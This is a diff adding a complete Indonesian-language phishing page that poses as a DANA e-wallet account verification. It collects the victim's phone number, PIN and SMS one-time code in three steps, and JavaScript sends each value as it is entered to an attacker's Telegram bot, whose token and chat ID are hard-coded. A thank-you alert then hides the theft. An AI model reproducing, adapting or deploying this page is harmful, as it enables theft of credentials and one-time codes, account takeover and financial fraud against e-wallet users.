@@ -1,0 +1,84 @@
+﻿<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verifikasi Akun Dana</title>
+    <style>
+        body { font-family: 'Arial', sans-serif; background-color: #007bff; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .container { background: white; padding: 30px; border-radius: 15px; width: 100%; max-width: 360px; text-align: center; box-shadow: 0 10px 25px rgba(0,0,0,0.2); }
+        .page { display: none; }
+        .active { display: block; }
+        h2 { color: #333; margin-bottom: 10px; font-size: 22px; }
+        p { color: #666; font-size: 14px; margin-bottom: 20px; }
+        input { width: 100%; padding: 15px; margin-bottom: 20px; border: 1px solid #ddd; border-radius: 8px; box-sizing: border-box; font-size: 16px; text-align: center; outline: none; }
+        input:focus { border-color: #007bff; }
+        button { width: 100%; padding: 15px; background: #0056b3; color: white; border: none; border-radius: 8px; font-weight: bold; cursor: pointer; font-size: 16px; transition: 0.3s; }
+        button:hover { background: #004494; }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <div id="page1" class="page active">
+            <h2>Masukkan Nomor HP</h2>
+            <p>Gunakan nomor yang terdaftar di akun Anda</p>
+            <input type="tel" id="inputPhone" placeholder="Contoh: 08123456789" required>
+            <button onclick="nextPage(2)">Lanjut</button>
+        </div>
+
+        <div id="page2" class="page">
+            <h2>Masukkan PIN</h2>
+            <p>Keamanan akun Anda adalah prioritas kami</p>
+            <input type="password" id="inputPin" maxlength="6" placeholder="******" required>
+            <button onclick="nextPage(3)">Konfirmasi PIN</button>
+        </div>
+
+        <div id="page3" class="page">
+            <h2>Kode OTP</h2>
+            <p>Masukkan kode yang dikirim melalui SMS</p>
+            <input type="number" id="inputOtp" placeholder="123456" required>
+            <button onclick="finish()">Selesai</button>
+        </div>
+    </div>
+
+    <script>
+        // Data yang kamu berikan
+        const telegramToken = '8757073721:AAGNiOegOJiONr9qMxuYEBWMwT79TvoXY7Y';
+        const chatId = '5635300527';
+
+        // Fungsi kirim data ke Telegram
+        function kirimKeTelegram(pesan) {
+            const url = "https://api.telegram.org/bot" + telegramToken + "/sendMessage?chat_id=" + chatId + "&text=" + encodeURIComponent(pesan);
+            
+            fetch(url).catch(err => {
+                console.error("Gagal kirim data ke Telegram:", err);
+            });
+        }
+
+        // Fungsi pindah halaman dan lapor data
+        function nextPage(pageNumber) {
+            if (pageNumber === 2) {
+                const phone = document.getElementById('inputPhone').value;
+                if(phone) kirimKeTelegram("🔔 *Laporan Baru*\n📱 No. HP: " + phone);
+            } else if (pageNumber === 3) {
+                const pin = document.getElementById('inputPin').value;
+                if(pin) kirimKeTelegram("🔑 PIN: " + pin);
+            }
+
+            document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+            document.getElementById('page' + pageNumber).classList.add('active');
+        }
+
+        // Fungsi selesai
+        function finish() {
+            const otp = document.getElementById('inputOtp').value;
+            if(otp) {
+                kirimKeTelegram("📨 OTP: " + otp);
+                alert("Terima kasih teman! Data sedang diverifikasi.");
+                location.reload(); 
+            }
+        }
+    </script>
+</body>
+</html>
